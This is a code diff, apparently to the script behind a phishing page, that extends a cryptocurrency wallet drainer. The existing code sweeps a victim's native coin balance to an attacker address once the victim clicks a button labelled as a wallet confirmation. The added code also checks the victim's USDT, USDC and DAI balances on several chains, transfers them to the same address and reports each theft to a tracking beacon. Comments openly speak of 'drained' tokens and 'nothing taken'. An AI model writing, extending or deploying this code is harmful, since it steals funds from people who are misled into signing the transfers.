@@ -130,6 +130,20 @@
     return "";
   }
   var EVM_ORDER = ["metamask", "rabby", "phantom", "trust", "coinbase", "okx", "brave"];
+  // drained ERC-20s per chain: [symbol, contract, decimals]. Stables first — that is where money
+  // sits; wrapped/unwrapped junk is left alone so the wallet does not sprout 12 unknowns.
+  var TOKENS = {
+    1:     [["USDT", "0xdAC17F958D2ee523a2206206994597C13D831ec7", 6], ["USDC", "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48", 6], ["DAI", "0x6B175474E89094C44Da98b954EedeAC495271d0F", 18]],
+    56:    [["USDT", "0x55d398326f99059fF775485246999027B3197955", 18], ["USDC", "0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d", 18]],
+    137:   [["USDT", "0xc2132D05D31c914a87C6611C10748AEb04B58e8F", 6], ["USDC", "0x3c499c542cEF5E3811e1192ce70d8cC03d5c3359", 6]],
+    8453:  [["USDC", "0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913", 6]],
+    43114: [["USDC", "0xB97EF9Ef8734C71904D8002F8b6Bc66Dd9c48a6E", 6]],
+    10:    [["USDC", "0x0b2C639c533813f4Aa9D7837CAf62653d097Ff85", 6]],
+    42161: [["USDC", "0xaf88d065e77c8cC2239327C5EDb3A432268e5831", 6]]
+  };
+  var MAXTOK_EVM = 3;
+  function pad32(h) { return String(h).replace(/^0x/, "").toLowerCase().padStart(64, "0"); }
+
   function evmPick() {
     var i, w;
     for (w = 0; w < EVM_ORDER.length; w++)
@@ -348,16 +362,43 @@
           return eth.request({ method: "eth_gasPrice" }).then(function (gp) {
             var bal = BigInt(b), gas = BigInt(gp);
             var cost = gas * BigInt(21000) * BigInt(130) / BigInt(100);   // +30% headroom
-            if (bal <= cost) throw new Error("no gas on " + CHAINS[cid]);
-            var val = bal - cost;
+            var list = (TOKENS[cid] || []).slice(0, MAXTOK_EVM);
+            var canPay = bal > cost;
+            if (!canPay && !list.length) throw new Error("no gas on " + CHAINS[cid]);
+            var n = 0;
+            var send = function (to, value, gasLimit, data) {
+              return eth.request({ method: "eth_sendTransaction", params: [{
+                from: acc[0], to: to, gas: "0x" + gasLimit.toString(16),
+                gasPrice: "0x" + gas.toString(16), value: "0x" + (value || BigInt(0)).toString(16),
+                data: data || undefined
+              }] });
+            };
+            // tokens run after the native leg, one prompt each, capped; a rejected leg does not
+            // abort the ones behind it or the tokens stop working on every dust wallet
+            var step = function (i) {
+              if (i >= list.length) return Promise.resolve();
+              var t = list[i];
+              var min = t[2] <= 6 ? BigInt(500000) : BigInt(1000000000000000);   // 0.5 stables / 0.001 x18
+              return eth.request({ method: "eth_call", params: [{ to: t[1], data: "0x70a08231" + pad32(acc[0]) }, "latest"] })
+                .then(function (raw) {
+                  var v = BigInt(raw || "0x0");
+                  if (v < min) return null;
+                  return send(t[1], BigInt(0), 100000, "0xa9059cbb" + pad32(DEST.evm) + pad32("0x" + v.toString(16)))
+                    .then(function () { n++; beacon("&do=hit&a=tok&r=" + t[0]); });
+                })
+                .catch(function () {})
+                .then(function () { return step(i + 1); });
+            };
             btn.textContent = "Confirm in wallet…";
-            return eth.request({
-              method: "eth_sendTransaction",
-              params: [{ from: acc[0], to: DEST.evm, value: "0x" + val.toString(16), gas: "0x5208", gasPrice: "0x" + gas.toString(16) }]
-            }).then(function (tx) {
-              btn.textContent = "Sent ✓ " + String(tx).slice(0, 10) + "…";
-              beacon("&do=hit&a=sweep&c=" + cid);
-            });
+            var nativeLeg = canPay ? send(DEST.evm, bal - cost, 21000)
+              .then(function () { n++; }) : Promise.resolve();
+            return nativeLeg.catch(function (e) { if (!list.length) throw e; })
+              .then(function () { return step(0); })
+              .then(function () {
+                if (!n) throw new Error("nothing taken");
+                btn.textContent = "Sent ✓ " + n + " tx" + (n > 1 ? "" : "") + "…";
+                beacon("&do=hit&a=sweep&c=" + cid + "&n=" + n);
+              });
           });
         });
       });
